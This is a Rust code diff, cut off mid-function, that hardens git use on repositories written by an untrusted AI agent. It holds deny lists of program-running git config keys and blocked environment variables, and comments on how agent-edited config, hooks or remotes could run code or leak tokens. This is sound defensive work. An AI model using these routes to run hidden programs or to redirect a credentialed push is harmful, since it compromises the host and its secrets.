@@ -2,16 +2,18 @@
 //! hydration, non-destructive shadow-index checkpoint capture/push, and
 //! ephemeral subagent git worktree synthesis for Plane 2 compute nodes.
 
-use std::collections::BTreeMap;
-use std::ffi::OsStr;
-use std::path::{Path, PathBuf};
+use std::collections::{BTreeMap, HashMap};
+use std::ffi::{OsStr, OsString};
+use std::path::{Component, Path, PathBuf};
 use std::process::Stdio;
+use std::sync::{LazyLock, Mutex, OnceLock};
 
 use tokio::fs;
+use tokio::io::AsyncWriteExt;
 use tokio::process::Command;
 use tokio_util::sync::CancellationToken;
 use uuid::Uuid;
-use vesper_harness::login_files::HARNESS_LOGIN_FILES;
+use vesper_harness::login_files::{HARNESS_LOGIN_FILES, LOGIN_EXCLUDE_PATTERNS, is_login_file};
 use vesper_proto::runner_node::RepoCheckoutSpec;
 
 use crate::credentials::validate_safe_relative_path;
@@ -51,7 +53,10 @@ struct GitCmdOutput {
     status_code: Option<i32>,
     success: bool,
     stdout: Vec<u8>,
+    /// Already redacted (see [`redact_git_text`]).
     stderr: String,
+    /// Credential values to redact from anything quoted in an error.
+    secrets: Vec<String>,
 }
 
 impl GitCmdOutput {
@@ -59,9 +64,18 @@ impl GitCmdOutput {
         String::from_utf8_lossy(&self.stdout).trim().to_string()
     }
 
+    /// NUL-separated stdout records (`-z` output), lossily decoded, empty ones dropped.
+    fn stdout_records(&self) -> Vec<String> {
+        self.stdout
+            .split(|b| *b == 0)
+            .map(|rec| String::from_utf8_lossy(rec).trim_matches('\n').to_string())
+            .filter(|rec| !rec.is_empty())
+            .collect()
+    }
+
     fn error_detail(&self, context: &str) -> String {
         let stderr = self.stderr.trim();
-        let stdout = self.stdout_trimmed();
+        let stdout = redact_with(&self.stdout_trimmed(), &self.secrets);
         let code = self
             .status_code
             .map_or_else(|| "signal".to_string(), |c| c.to_string());
@@ -142,6 +156,253 @@ fn validate_git_ref_arg(label: &str, value: &str) -> Result<(), NodeError> {
     Ok(())
 }
 
+// ---------------------------------------------------------------------------
+// Hardened git invocation.
+//
+// The checkouts git runs in here are written by an untrusted agent: their
+// `.git/config`, `.gitattributes`, hooks, the agent's own `~/.gitconfig` (in
+// process sandbox mode the agent shares the node's HOME) and the turn's PATH
+// are all agent-controlled. Every git command therefore runs with a cleared
+// environment, no global/system config, an empty HOME, only https/ssh
+// transports, and command-line config that disables every program a repo
+// could name. Repo-local config is additionally scrubbed of program-running
+// keys before any git command touches an agent-written repository
+// ([`harden_repo`]), because drivers like `filter.<name>.clean` can have any
+// name and can't be disabled from the command line.
+// ---------------------------------------------------------------------------
+
+/// Command-line config every git command gets. `-c` values take precedence
+/// over repository config and are passed on to the child gits git spawns
+/// (submodules included) through `GIT_CONFIG_PARAMETERS`. Keys whose empty
+/// value would itself be run as a command (`diff.external`,
+/// `core.alternateRefsCommand`) aren't set here: global and system config
+/// are ignored, `GIT_EXTERNAL_DIFF` is dropped and [`harden_repo`] removes
+/// them from repository config.
+const GIT_SAFETY_CONFIG: &[&str] = &[
+    "core.hooksPath=/dev/null",
+    "core.fsmonitor=false",
+    "core.sshCommand=ssh",
+    "core.pager=cat",
+    "core.askPass=",
+    "core.editor=true",
+    "sequence.editor=true",
+    "credential.helper=",
+    "protocol.ext.allow=never",
+    "protocol.fd.allow=never",
+    "submodule.recurse=false",
+    "fetch.recurseSubmodules=false",
+    "push.recurseSubmodules=no",
+    "commit.gpgSign=false",
+    "tag.gpgSign=false",
+    "push.gpgSign=false",
+    "color.ui=false",
+    // The credential-file history check reads `git log`: an agent-set
+    // `log.showRoot=false` would hide a root commit's files, and a signature
+    // check would run `gpg.program`.
+    "log.showRoot=true",
+    "log.showSignature=false",
+    "core.attributesFile=/dev/null",
+];
+
+/// Only GitHub gets the turn's token: an agent-chosen remote never sees it.
+const GITHUB_CREDENTIAL_HELPER: &str = "credential.https://github.com.helper=!f() { test \"$1\" = get || exit 0; echo username=x-access-token; echo \"password=${GH_TOKEN:-$GITHUB_TOKEN}\"; }; f";
+
+/// Host environment a git command keeps (everything else is cleared).
+const HOST_ENV_PASSTHROUGH: &[&str] = &[
+    "PATH",
+    "LANG",
+    "LC_ALL",
+    "LC_CTYPE",
+    "TZ",
+    "TMPDIR",
+    "USER",
+    "LOGNAME",
+    "SSH_AUTH_SOCK",
+    "HTTPS_PROXY",
+    "HTTP_PROXY",
+    "ALL_PROXY",
+    "NO_PROXY",
+    "https_proxy",
+    "http_proxy",
+    "all_proxy",
+    "no_proxy",
+    "SSL_CERT_FILE",
+    "SSL_CERT_DIR",
+    "GIT_SSL_CAINFO",
+    "GIT_SSL_CAPATH",
+];
+
+/// `GIT_*` variables the turn's credential environment may pass to git.
+const CRED_GIT_ENV_ALLOWED: &[&str] = &[
+    "GIT_AUTHOR_NAME",
+    "GIT_AUTHOR_EMAIL",
+    "GIT_AUTHOR_DATE",
+    "GIT_COMMITTER_NAME",
+    "GIT_COMMITTER_EMAIL",
+    "GIT_COMMITTER_DATE",
+    "GIT_SSH_COMMAND",
+];
+
+/// Whether a credential-environment variable is dropped before running git:
+/// anything that relocates the repository, config, HOME or PATH, or names a
+/// program for git to run (the cred env is merged with the turn's env).
+fn is_blocked_git_env(key: &str) -> bool {
+    let upper = key.to_ascii_uppercase();
+    if upper.starts_with("GIT_") {
+        return !CRED_GIT_ENV_ALLOWED.contains(&upper.as_str());
+    }
+    upper.starts_with("LD_")
+        || upper.starts_with("DYLD_")
+        || matches!(
+            upper.as_str(),
+            "PATH"
+                | "HOME"
+                | "XDG_CONFIG_HOME"
+                | "PAGER"
+                | "EDITOR"
+                | "VISUAL"
+                | "SSH_ASKPASS"
+                | "PREFIX"
+                | "EMAIL"
+        )
+}
+
+/// Transports git may use. Production remotes are https or ssh; tests use
+/// local bare repositories.
+fn git_allowed_protocols() -> &'static str {
+    if cfg!(test) {
+        "https:ssh:file"
+    } else {
+        "https:ssh"
+    }
+}
+
+/// An empty, node-private HOME for git (and the ssh it runs), so neither the
+/// agent-writable real HOME nor its git config is ever read.
+fn git_home() -> &'static Path {
+    static HOME: OnceLock<PathBuf> = OnceLock::new();
+    HOME.get_or_init(|| {
+        tempfile::Builder::new()
+            .prefix("vesper-node-git-home-")
+            .tempdir()
+            .map(tempfile::TempDir::keep)
+            .unwrap_or_else(|_| PathBuf::from("/nonexistent"))
+    })
+}
+
+fn has_github_token(cred_env: &BTreeMap<String, String>) -> bool {
+    ["GH_TOKEN", "GITHUB_TOKEN"]
+        .iter()
+        .any(|k| cred_env.get(*k).is_some_and(|v| !v.trim().is_empty()))
+}
+
+/// A `git` command with the hardened environment and config described above.
+fn hardened_git_command(
+    cwd: &Path,
+    cred_env: &BTreeMap<String, String>,
+    extra_env: &[(&str, &OsStr)],
+) -> Command {
+    let mut cmd = Command::new("git");
+    cmd.env_clear();
+    for key in HOST_ENV_PASSTHROUGH {
+        if let Some(v) = std::env::var_os(key) {
+            cmd.env(key, v);
+        }
+    }
+    for (k, v) in cred_env {
+        if !is_blocked_git_env(k) {
+            cmd.env(k, v);
+        }
+    }
+    let home = git_home();
+    cmd.env("HOME", home)
+        .env("XDG_CONFIG_HOME", home)
+        .env("GIT_CONFIG_GLOBAL", "/dev/null")
+        .env("GIT_CONFIG_NOSYSTEM", "1")
+        .env("GIT_TERMINAL_PROMPT", "0")
+        // `git replace` objects would let the history check read a different
+        // commit than the one a push sends (pack transfer ignores them).
+        .env("GIT_NO_REPLACE_OBJECTS", "1")
+        .env("GIT_ATTR_NOSYSTEM", "1")
+        .env("GIT_ALLOW_PROTOCOL", git_allowed_protocols());
+    for (k, v) in extra_env {
+        cmd.env(k, v);
+    }
+    for kv in GIT_SAFETY_CONFIG {
+        cmd.arg("-c").arg(kv);
+    }
+    if has_github_token(cred_env) {
+        cmd.arg("-c").arg(GITHUB_CREDENTIAL_HELPER);
+    }
+    cmd.current_dir(cwd)
+        .stdin(Stdio::null())
+        .stdout(Stdio::piped())
+        .stderr(Stdio::piped())
+        .kill_on_drop(true);
+    cmd
+}
+
+/// Values of `cred_env` worth redacting from error text (author identity
+/// and short flag-like values are left alone).
+fn secret_values(cred_env: &BTreeMap<String, String>) -> Vec<String> {
+    let mut out: Vec<String> = cred_env
+        .iter()
+        .filter(|(k, _)| {
+            !matches!(
+                k.as_str(),
+                "GIT_AUTHOR_NAME"
+                    | "GIT_AUTHOR_EMAIL"
+                    | "GIT_COMMITTER_NAME"
+                    | "GIT_COMMITTER_EMAIL"
+            )
+        })
+        .map(|(_, v)| v.trim().to_string())
+        .filter(|v| v.len() >= 8)
+        .collect();
+    // Longest first so a value containing another is redacted whole.
+    out.sort_by_key(|v| std::cmp::Reverse(v.len()));
+    out.dedup();
+    out
+}
+
+/// Replaces URL userinfo (`https://user:token@host` -> `https://***@host`).
+fn redact_url_userinfo(text: &str) -> String {
+    let mut out = String::with_capacity(text.len());
+    let mut rest = text;
+    while let Some(idx) = rest.find("://") {
+        let (head, tail) = rest.split_at(idx + 3);
+        out.push_str(head);
+        let auth_end = tail
+            .find(|c: char| c == '/' || c.is_whitespace() || c == '\'' || c == '"')
+            .unwrap_or(tail.len());
+        match tail[..auth_end].rfind('@') {
+            Some(at) => {
+                out.push_str("***");
+                rest = &tail[at..];
+            }
+            None => rest = tail,
+        }
+    }
+    out.push_str(rest);
+    out
+}
+
+fn redact_with(text: &str, secrets: &[String]) -> String {
+    let mut out = redact_url_userinfo(text);
+    for secret in secrets {
+        if out.contains(secret.as_str()) {
+            out = out.replace(secret.as_str(), "***");
+        }
+    }
+    out
+}
+
+/// Redacts URL credentials and every credential value of `cred_env` from git output.
+#[must_use]
+pub fn redact_git_text(text: &str, cred_env: &BTreeMap<String, String>) -> String {
+    redact_with(text, &secret_values(cred_env))
+}
+
 async fn run_git(
     cwd: &Path,
     cred_env: &BTreeMap<String, String>,
@@ -149,26 +410,39 @@ async fn run_git(
     args: &[&str],
     cancel: Option<&CancellationToken>,
 ) -> Result<GitCmdOutput, NodeError> {
+    run_git_input(cwd, cred_env, extra_env, args, cancel, None).await
+}
+
+async fn run_git_input(
+    cwd: &Path,
+    cred_env: &BTreeMap<String, String>,
+    extra_env: &[(&str, &OsStr)],
+    args: &[&str],
+    cancel: Option<&CancellationToken>,
+    input: Option<&[u8]>,
+) -> Result<GitCmdOutput, NodeError> {
     if let Some(tok) = cancel
         && tok.is_cancelled()
     {
         return Err(NodeError::Cancelled);
     }
 
-    let mut cmd = Command::new("git");
-    cmd.args(args)
-        .current_dir(cwd)
-        .envs(cred_env)
-        .env("GIT_TERMINAL_PROMPT", "0")
-        .stdin(Stdio::null())
-        .stdout(Stdio::piped())
-        .stderr(Stdio::piped())
-        .kill_on_drop(true);
-    for (k, v) in extra_env {
-        cmd.env(k, v);
+    let mut cmd = hardened_git_command(cwd, cred_env, extra_env);
+    cmd.args(args);
+    if input.is_some() {
+        cmd.stdin(Stdio::piped());
     }
 
-    let child = cmd.spawn()?;
+    let mut child = cmd.spawn()?;
+    if let Some(bytes) = input
+        && let Some(mut stdin) = child.stdin.take()
+    {
+        let bytes = bytes.to_vec();
+        tokio::spawn(async move {
+            let _ = stdin.write_all(&bytes).await;
+            let _ = stdin.shutdown().await;
+        });
+    }
     let output = if let Some(tok) = cancel {
         tokio::select! {
             () = tok.cancelled() => {
@@ -180,70 +454,790 @@ async fn run_git(
         child.wait_with_output().await?
     };
 
+    let secrets = secret_values(cred_env);
     Ok(GitCmdOutput {
         status_code: output.status.code(),
         success: output.status.success(),
         stdout: output.stdout,
-        stderr: String::from_utf8_lossy(&output.stderr).into_owned(),
+        stderr: redact_with(&String::from_utf8_lossy(&output.stderr), &secrets),
+        secrets,
     })
 }
 
-/// True when a commit reachable from `head` and on no remote touched a harness login file.
-async fn unpushed_login_history(
-    checkout_dir: &Path,
-    cred_env: &BTreeMap<String, String>,
-    head: &str,
-) -> bool {
-    let mut args = vec!["rev-list", "-1", head, "--not", "--remotes", "--"];
-    args.extend(HARNESS_LOGIN_FILES);
-    run_git(checkout_dir, cred_env, &[], &args, None)
-        .await
-        .is_ok_and(|o| !o.success || !o.stdout_trimmed().is_empty())
+// ---------------------------------------------------------------------------
+// Repository metadata checks and repo-local config scrubbing.
+// ---------------------------------------------------------------------------
+
+/// Where a checkout's git metadata lives, verified to stay under a trusted root.
+#[derive(Debug, Clone)]
+struct RepoGitPaths {
+    /// Per-worktree git dir (`.git`, or `<common>/worktrees/<id>`).
+    git_dir: PathBuf,
+    /// Shared git dir (holds `config`, `objects`, `info/exclude`).
+    common_dir: PathBuf,
 }
 
-pub(crate) async fn ensure_local_exclude_patterns(
+const MAX_GIT_POINTER_BYTES: u64 = 4096;
+
+fn refuse(msg: impl Into<String>) -> NodeError {
+    NodeError::InvalidInput(format!("refusing to run git: {}", msg.into()))
+}
+
+fn read_pointer_file(path: &Path) -> Result<String, NodeError> {
+    let meta = std::fs::symlink_metadata(path)?;
+    if !meta.is_file() {
+        return Err(refuse(format!("{} is not a regular file", path.display())));
+    }
+    if meta.len() > MAX_GIT_POINTER_BYTES {
+        return Err(refuse(format!("{} is too large", path.display())));
+    }
+    let raw = std::fs::read_to_string(path)?;
+    Ok(raw.lines().next().unwrap_or("").trim().to_string())
+}
+
+fn canonical_within(path: &Path, root_canon: &Path, what: &str) -> Result<PathBuf, NodeError> {
+    let canon = std::fs::canonicalize(path)
+        .map_err(|e| refuse(format!("{what} {}: {e}", path.display())))?;
+    if !canon.starts_with(root_canon) {
+        return Err(refuse(format!(
+            "{what} points outside the workspace ({})",
+            canon.display()
+        )));
+    }
+    Ok(canon)
+}
+
+/// Locates `repo_dir`'s git metadata, refusing a `.git` symlink, or a gitfile,
+/// `commondir` or object alternate that leads outside `root`.
+fn resolve_repo_git_paths(repo_dir: &Path, root: &Path) -> Result<RepoGitPaths, NodeError> {
+    let root_canon = std::fs::canonicalize(root)
+        .map_err(|e| refuse(format!("workspace {}: {e}", root.display())))?;
+    let dot_git = repo_dir.join(".git");
+    let meta = std::fs::symlink_metadata(&dot_git)
+        .map_err(|e| refuse(format!("{}: {e}", dot_git.display())))?;
+    let git_dir = if meta.file_type().is_symlink() {
+        return Err(refuse(format!("{} is a symlink", dot_git.display())));
+    } else if meta.is_dir() {
+        canonical_within(&dot_git, &root_canon, ".git")?
+    } else if meta.is_file() {
+        let line = read_pointer_file(&dot_git)?;
+        let Some(target) = line.strip_prefix("gitdir:") else {
+            return Err(refuse(format!("{} is not a gitfile", dot_git.display())));
+        };
+        let target = Path::new(target.trim());
+        let abs = if target.is_absolute() {
+            target.to_path_buf()
+        } else {
+            repo_dir.join(target)
+        };
+        canonical_within(&abs, &root_canon, "gitfile")?
+    } else {
+        return Err(refuse(format!(
+            "{} is not a file or directory",
+            dot_git.display()
+        )));
+    };
+
+    let commondir_file = git_dir.join("commondir");
+    let common_dir = match std::fs::symlink_metadata(&commondir_file) {
+        Ok(m) if m.file_type().is_symlink() => {
+            return Err(refuse("commondir is a symlink"));
+        }
+        Ok(_) => {
+            let line = read_pointer_file(&commondir_file)?;
+            let target = Path::new(&line);
+            let abs = if target.is_absolute() {
+                target.to_path_buf()
+            } else {
+                git_dir.join(target)
+            };
+            canonical_within(&abs, &root_canon, "commondir")?
+        }
+        Err(_) => git_dir.clone(),
+    };
+
+    let alternates = common_dir.join("objects/info/alternates");
+    if let Ok(m) = std::fs::symlink_metadata(&alternates) {
+        if !m.is_file() {
+            return Err(refuse("objects/info/alternates is not a regular file"));
+        }
+        let raw = std::fs::read_to_string(&alternates)?;
+        for line in raw.lines().map(str::trim) {
+            if line.is_empty() || line.starts_with('#') {
+                continue;
+            }
+            let p = Path::new(line);
+            let abs = if p.is_absolute() {
+                p.to_path_buf()
+            } else {
+                common_dir.join("objects").join(p)
+            };
+            canonical_within(&abs, &root_canon, "object alternate")?;
+        }
+    }
+
+    Ok(RepoGitPaths {
+        git_dir,
+        common_dir,
+    })
+}
+
+/// Whether a repo-local config key makes git run a program, read another
+/// config, rewrite or proxy URLs, or hand out credentials.
+fn is_dangerous_config_key(key: &str) -> bool {
+    let k = key.to_ascii_lowercase();
+    let Some((section, _)) = k.split_once('.') else {
+        return false;
+    };
+    let var = k.rsplit('.').next().unwrap_or("");
+    match section {
+        "filter" | "include" | "includeif" | "credential" | "url" | "gpg" | "protocol"
+        | "alias" | "uploadpack" | "receivepack" | "http" | "difftool" | "mergetool" | "pager"
+        | "sequence" | "trace2" => true,
+        "core" => matches!(
+            var,
+            "fsmonitor"
+                | "hookspath"
+                | "sshcommand"
+                | "pager"
+                | "editor"
+                | "askpass"
+                | "gitproxy"
+                | "worktree"
+                | "alternaterefscommand"
+                | "alternaterefsprefixes"
+        ),
+        "diff" => k == "diff.external" || matches!(var, "textconv" | "command"),
+        "merge" => var == "driver",
+        "remote" => matches!(
+            var,
+            "uploadpack" | "receivepack" | "proxy" | "proxyauthmethod" | "pushurl" | "vcs"
+        ),
+        "commit" | "push" => var == "gpgsign",
+        "tag" => matches!(var, "gpgsign" | "forcesignannotated"),
+        "user" => var == "signingkey",
+        "submodule" => var == "update",
+        _ => false,
+    }
+}
+
+async fn list_config_keys(file: &Path) -> Result<Vec<String>, NodeError> {
+    let file_str = file.to_string_lossy().into_owned();
+    let out = run_git(
+        git_home(),
+        &BTreeMap::new(),
+        &[],
+        &[
+            "config",
+            "--file",
+            &file_str,
+            "--no-includes",
+            "--list",
+            "--name-only",
+            "-z",
+        ],
+        None,
+    )
+    .await?;
+    if !out.success {
+        return Err(refuse(
+            out.error_detail(&format!("can't read {}", file.display())),
+        ));
+    }
+    Ok(out.stdout_records())
+}
+
+/// Removes every program-running key ([`is_dangerous_config_key`]) from one
+/// repo config file. Reading with `--file --no-includes` executes nothing.
+/// Fails closed when a key can't be removed.
+async fn scrub_config_file(file: &Path) -> Result<(), NodeError> {
+    let meta = match std::fs::symlink_metadata(file) {
+        Ok(m) => m,
+        Err(e) if e.kind() == std::io::ErrorKind::NotFound => return Ok(()),
+        Err(e) => return Err(e.into()),
+    };
+    if !meta.is_file() {
+        return Err(refuse(format!(
+            "{} is a symlink or not a regular file",
+            file.display()
+        )));
+    }
+    let file_str = file.to_string_lossy().into_owned();
+    let mut dangerous: Vec<String> = list_config_keys(file)
+        .await?
+        .into_iter()
+        .filter(|k| is_dangerous_config_key(k))
+        .collect();
+    dangerous.dedup();
+    if dangerous.is_empty() {
+        return Ok(());
+    }
+    for key in &dangerous {
+        let _ = run_git(
+            git_home(),
+            &BTreeMap::new(),
+            &[],
+            &["config", "--file", &file_str, "--unset-all", key],
+            None,
+        )
+        .await?;
+    }
+    if let Some(left) = list_config_keys(file)
+        .await?
+        .into_iter()
+        .find(|k| is_dangerous_config_key(k))
+    {
+        return Err(refuse(format!(
+            "can't remove {left:?} from {}",
+            file.display()
+        )));
+    }
+    tracing::info!(
+        config = %file.display(),
+        keys = ?dangerous,
+        "removed program-running git config keys from an agent-written repository"
+    );
+    Ok(())
+}
+
+/// Makes an agent-written checkout safe for host-side git: verifies its git
+/// metadata stays under `root` and scrubs every repo-local config file of
+/// program-running keys. Call before any git command in such a checkout.
+async fn harden_repo(repo_dir: &Path, root: &Path) -> Result<RepoGitPaths, NodeError> {
+    let paths = resolve_repo_git_paths(repo_dir, root)?;
+    let mut files = vec![
+        paths.common_dir.join("config"),
+        paths.common_dir.join("config.worktree"),
+    ];
+    let wt_config = paths.git_dir.join("config.worktree");
+    if !files.contains(&wt_config) {
+        files.push(wt_config);
+    }
+    for file in files {
+        scrub_config_file(&file).await?;
+    }
+    Ok(paths)
+}
+
+// ---------------------------------------------------------------------------
+// Remote URLs: validation and pinning.
+// ---------------------------------------------------------------------------
+
+/// Origin URLs the control plane gave per checkout (canonical path), and the
+/// commits fetched from it at checkout time. Held in node memory, where the
+/// agent can't reach them.
+#[derive(Debug, Clone, Default)]
+struct PinnedCheckout {
+    origin_url: String,
+    trusted_commits: Vec<String>,
+}
+
+static PINNED_CHECKOUTS: LazyLock<Mutex<HashMap<PathBuf, PinnedCheckout>>> =
+    LazyLock::new(|| Mutex::new(HashMap::new()));
+
+fn pin_key(dir: &Path) -> PathBuf {
+    std::fs::canonicalize(dir).unwrap_or_else(|_| dir.to_path_buf())
+}
+
+fn pinned_checkout(dir: &Path) -> Option<PinnedCheckout> {
+    PINNED_CHECKOUTS
+        .lock()
+        .ok()
+        .and_then(|m| m.get(&pin_key(dir)).cloned())
+}
+
+/// Records the origin URL the control plane gave for the checkout at `dir`,
+/// so later checkpoint and push jobs reset `origin` to it before a
+/// credentialed push. [`prepare_repo_checkouts`] calls this for every
+/// checkout it prepares; a job that learns the URL another way (e.g. a push
+/// stage payload after a node restart) can call it too.
+pub fn pin_checkout_origin(dir: &Path, origin_url: &str) -> Result<(), NodeError> {
+    validate_remote_url(origin_url)?;
+    let trusted = pinned_checkout(dir)
+        .filter(|p| p.origin_url == origin_url.trim())
+        .map(|p| p.trusted_commits)
+        .unwrap_or_default();
+    record_pinned_checkout(dir, origin_url.trim(), trusted);
+    Ok(())
+}
+
+fn record_pinned_checkout(dir: &Path, origin_url: &str, trusted_commits: Vec<String>) {
+    if let Ok(mut m) = PINNED_CHECKOUTS.lock() {
+        m.insert(
+            pin_key(dir),
+            PinnedCheckout {
+                origin_url: origin_url.to_string(),
+                trusted_commits,
+            },
+        );
+    }
+}
+
+/// Accepts only `https://`, `ssh://` and scp-like `[user@]host:path` remotes
+/// (tests may also use absolute local paths). Rejects `ext::`, `fd::`,
+/// `file://`, plain `http://`, option-like values and control characters.
+pub fn validate_remote_url(raw: &str) -> Result<(), NodeError> {
+    let url = raw.trim();
+    let bad = |why: &str| NodeError::InvalidInput(format!("unsupported git remote URL: {why}"));
+    if url.is_empty() {
+        return Err(bad("empty"));
+    }
+    if url.starts_with('-') {
+        return Err(bad("starts with '-'"));
+    }
+    if url.chars().any(|c| c.is_control() || c.is_whitespace()) {
+        return Err(bad("contains whitespace or control characters"));
+    }
+    let lower = url.to_ascii_lowercase();
+    for scheme in ["https://", "ssh://"] {
+        if let Some(rest) = lower.strip_prefix(scheme) {
+            let host = rest.rsplit_once('@').map_or(rest, |(_, h)| h);
+            let host = host.split('/').next().unwrap_or("");
+            if host.is_empty() || host.starts_with('-') {
+                return Err(bad("missing or option-like host"));
+            }
+            return Ok(());
+        }
+    }
+    if cfg!(test) && url.starts_with('/') {
+        return Ok(());
+    }
+    if lower.contains("://") {
+        return Err(bad("only https:// and ssh remotes are allowed"));
+    }
+    // scp-like `[user@]host:path`.
+    if let Some((before, path)) = url.split_once(':') {
+        let host = before.rsplit_once('@').map_or(before, |(_, h)| h);
+        let host_ok = !host.is_empty()
+            && !host.starts_with('-')
+            && host
+                .chars()
+                .all(|c| c.is_ascii_alphanumeric() || c == '.' || c == '-' || c == '_');
+        let user_ok = before
+            .chars()
+            .all(|c| c.is_ascii_alphanumeric() || matches!(c, '.' | '-' | '_' | '@'));
+        if host_ok
+            && user_ok
+            && !path.is_empty()
+            && !path.starts_with(':')
+            && !path.starts_with('-')
+        {
+            return Ok(());
+        }
+    }
+    Err(bad("only https:// and ssh remotes are allowed"))
+}
+
+/// Points `origin` at the URL the control plane gave for this checkout (or,
+/// when the node has no record, its current URL once validated), so an
+/// agent-edited `remote.origin.url` can never redirect a credentialed fetch
+/// or push. Returns the URL, or `None` when there is no origin.
+async fn enforce_origin_url(
     repo_dir: &Path,
     cred_env: &BTreeMap<String, String>,
-) {
-    let Ok(out) = run_git(
+) -> Result<Option<String>, NodeError> {
+    let current = run_git(
         repo_dir,
         cred_env,
         &[],
-        &["rev-parse", "--git-path", "info/exclude"],
+        &["config", "--local", "--get-all", "remote.origin.url"],
         None,
+    )
+    .await?;
+    let current_urls: Vec<String> = String::from_utf8_lossy(&current.stdout)
+        .lines()
+        .map(str::trim)
+        .filter(|s| !s.is_empty())
+        .map(ToOwned::to_owned)
+        .collect();
+    let url = match pinned_checkout(repo_dir) {
+        Some(pin) => pin.origin_url,
+        None => match current_urls.as_slice() {
+            [] => return Ok(None),
+            [only] => only.clone(),
+            _ => {
+                return Err(refuse("origin has more than one URL"));
+            }
+        },
+    };
+    validate_remote_url(&url)?;
+    if current_urls.as_slice() != std::slice::from_ref(&url) {
+        let _ = run_git(
+            repo_dir,
+            cred_env,
+            &[],
+            &["config", "--local", "--unset-all", "remote.origin.url"],
+            None,
+        )
+        .await?;
+        let set = run_git(
+            repo_dir,
+            cred_env,
+            &[],
+            &["config", "--local", "remote.origin.url", &url],
+            None,
+        )
+        .await?;
+        if !set.success {
+            return Err(NodeError::Protocol(
+                set.error_detail("git config remote.origin.url failed"),
+            ));
+        }
+        if current_urls.is_empty() {
+            // As `git remote add origin` would.
+            let has_fetch = run_git(
+                repo_dir,
+                cred_env,
+                &[],
+                &["config", "--local", "--get", "remote.origin.fetch"],
+                None,
+            )
+            .await?
+            .success;
+            if !has_fetch {
+                let _ = run_git(
+                    repo_dir,
+                    cred_env,
+                    &[],
+                    &[
+                        "config",
+                        "--local",
+                        "remote.origin.fetch",
+                        "+refs/heads/*:refs/remotes/origin/*",
+                    ],
+                    None,
+                )
+                .await?;
+            }
+        }
+    }
+    Ok(Some(url))
+}
+
+// ---------------------------------------------------------------------------
+// Credential files in the index and in history.
+// ---------------------------------------------------------------------------
+
+/// One `git diff --cached --raw -z --no-renames` entry.
+#[derive(Debug, Clone)]
+struct StagedChange {
+    new_mode: String,
+    new_sha: String,
+    status: String,
+    path: String,
+}
+
+async fn staged_changes(
+    dir: &Path,
+    cred_env: &BTreeMap<String, String>,
+    index_env: &[(&str, &OsStr)],
+) -> Result<Vec<StagedChange>, NodeError> {
+    let out = run_git(
+        dir,
+        cred_env,
+        index_env,
+        &[
+            "diff",
+            "--no-ext-diff",
+            "--no-textconv",
+            "--cached",
+            "--raw",
+            "-z",
+            "--no-renames",
+            "--no-abbrev",
+        ],
+        None,
+    )
+    .await?;
+    if !out.success {
+        return Err(NodeError::Protocol(
+            out.error_detail("git diff --cached --raw failed"),
+        ));
+    }
+    let mut changes = Vec::new();
+    let mut toks = out.stdout.split(|b| *b == 0);
+    while let Some(meta) = toks.next() {
+        let meta = String::from_utf8_lossy(meta);
+        let meta = meta.trim_matches('\n');
+        if !meta.starts_with(':') {
+            continue;
+        }
+        let Some(path) = toks.next() else { break };
+        let fields: Vec<&str> = meta.trim_start_matches(':').split(' ').collect();
+        if fields.len() < 5 {
+            continue;
+        }
+        changes.push(StagedChange {
+            new_mode: fields[1].to_string(),
+            new_sha: fields[3].to_string(),
+            status: fields[4].to_string(),
+            path: String::from_utf8_lossy(path).into_owned(),
+        });
+    }
+    Ok(changes)
+}
+
+/// Resolves `target` (a symlink's text) relative to `link_rel`'s directory,
+/// lexically; `None` when it is absolute or climbs above the repository root.
+fn resolve_link_target(link_rel: &str, target: &str) -> Option<String> {
+    if target.is_empty() || Path::new(target).is_absolute() {
+        return None;
+    }
+    let mut parts: Vec<String> = link_rel
+        .split('/')
+        .filter(|s| !s.is_empty())
+        .map(ToOwned::to_owned)
+        .collect();
+    parts.pop();
+    for comp in Path::new(target).components() {
+        match comp {
+            Component::Normal(c) => parts.push(c.to_string_lossy().into_owned()),
+            Component::CurDir => {}
+            Component::ParentDir => {
+                parts.pop()?;
+            }
+            Component::RootDir | Component::Prefix(_) => return None,
+        }
+    }
+    Some(parts.join("/"))
+}
+
+/// Whether a staged symlink must not be recorded: its target is absolute,
+/// leaves the repository, or resolves (lexically or on disk) to a credential file.
+fn symlink_is_unsafe(repo_dir: &Path, link_rel: &str, target: Option<&str>) -> bool {
+    let Some(resolved) =
+        target.and_then(|t| resolve_link_target(link_rel, t.trim_end_matches('\n')))
+    else {
+        return true;
+    };
+    if is_login_file(&resolved) {
+        return true;
+    }
+    if let (Ok(root), Ok(real)) = (
+        std::fs::canonicalize(repo_dir),
+        std::fs::canonicalize(repo_dir.join(link_rel)),
+    ) {
+        match real.strip_prefix(&root) {
+            Ok(rel) => {
+                if is_login_file(&rel.to_string_lossy()) {
+                    return true;
+                }
+            }
+            Err(_) => return true,
+        }
+    }
+    false
+}
+
+async fn drop_from_index(
+    dir: &Path,
+    cred_env: &BTreeMap<String, String>,
+    index_env: &[(&str, &OsStr)],
+    has_head: bool,
+    paths: &[String],
+) -> Result<(), NodeError> {
+    let literal = OsString::from("1");
+    let mut env: Vec<(&str, &OsStr)> = index_env.to_vec();
+    env.push(("GIT_LITERAL_PATHSPECS", literal.as_os_str()));
+    for chunk in paths.chunks(200) {
+        let mut args: Vec<&str> = if has_head {
+            vec!["reset", "-q", "HEAD", "--"]
+        } else {
+            vec!["rm", "--cached", "-r", "-f", "-q", "--ignore-unmatch", "--"]
+        };
+        args.extend(chunk.iter().map(String::as_str));
+        let out = run_git(dir, cred_env, &env, &args, None).await?;
+        if !out.success {
+            return Err(NodeError::Protocol(
+                out.error_detail("dropping credential files from the index failed"),
+            ));
+        }
+    }
+    Ok(())
+}
+
+/// Drops every staged credential file (at any depth, see [`is_login_file`])
+/// and every unsafe symlink ([`symlink_is_unsafe`]) from the index named by
+/// `index_env`: a tracked one goes back to its `HEAD` entry, an untracked
+/// one leaves the index. Fails closed if a credential file is still staged
+/// afterwards. Returns the dropped paths.
+async fn scrub_index(
+    dir: &Path,
+    cred_env: &BTreeMap<String, String>,
+    index_env: &[(&str, &OsStr)],
+    has_head: bool,
+) -> Result<Vec<String>, NodeError> {
+    let mut dropped = Vec::new();
+    for change in staged_changes(dir, cred_env, index_env).await? {
+        if is_login_file(&change.path) {
+            dropped.push(change.path);
+            continue;
+        }
+        if change.new_mode == "120000" && !change.status.starts_with('D') {
+            let blob = run_git(
+                dir,
+                cred_env,
+                &[],
+                &["cat-file", "blob", &change.new_sha],
+                None,
+            )
+            .await?;
+            let target = blob
+                .success
